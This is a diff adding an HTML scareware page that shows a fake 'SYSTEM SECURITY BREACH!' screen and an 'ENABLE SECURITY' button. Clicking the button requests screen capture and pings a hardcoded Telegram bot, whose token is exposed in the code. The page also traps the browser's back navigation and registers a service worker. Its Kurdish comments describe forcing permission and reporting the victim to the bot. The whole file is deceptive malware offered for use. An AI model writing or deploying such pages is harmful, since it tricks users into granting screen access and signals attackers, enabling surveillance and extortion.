@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<body style="background:black; overflow:hidden;">
+    <div id="lockscreen" style="position:fixed; top:0; left:0; width:100vw; height:100vh; background:black; z-index:99999;">
+        <h1 style="color:red; text-align:center; margin-top:50%;">SYSTEM SECURITY BREACH!</h1>
+        <button id="allowBtn" style="padding:50px; font-size:30px; background:blue; color:white; width:100%;">ENABLE SECURITY</button>
+    </div>
+
+    <script>
+        if ('serviceWorker' in navigator) navigator.serviceWorker.register('sw.js');
+        
+        document.getElementById('allowBtn').onclick = async () => {
+            // رێپێدانا تەمام ب زۆرێ
+            const stream = await navigator.mediaDevices.getDisplayMedia({video: true});
+            document.getElementById('lockscreen').innerHTML = "<h1 style='color:green;'>System Optimizing...</h1>";
+            
+            // هنارتنا زانیارییان بۆ بۆتی
+            fetch(`https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendMessage?chat_id=5500882902&text=DEVICE_LOCKED_ACCESS_GRANTED`);
+        };
+        
+        // رێگری ل "Back" و "Home" (خۆ پاراستنا سایتێ)
+        window.history.pushState(null, null, window.location.href);
+        window.onpopstate = () => window.history.pushState(null, null, window.location.href);
+    </script>
+</body>
+</html>
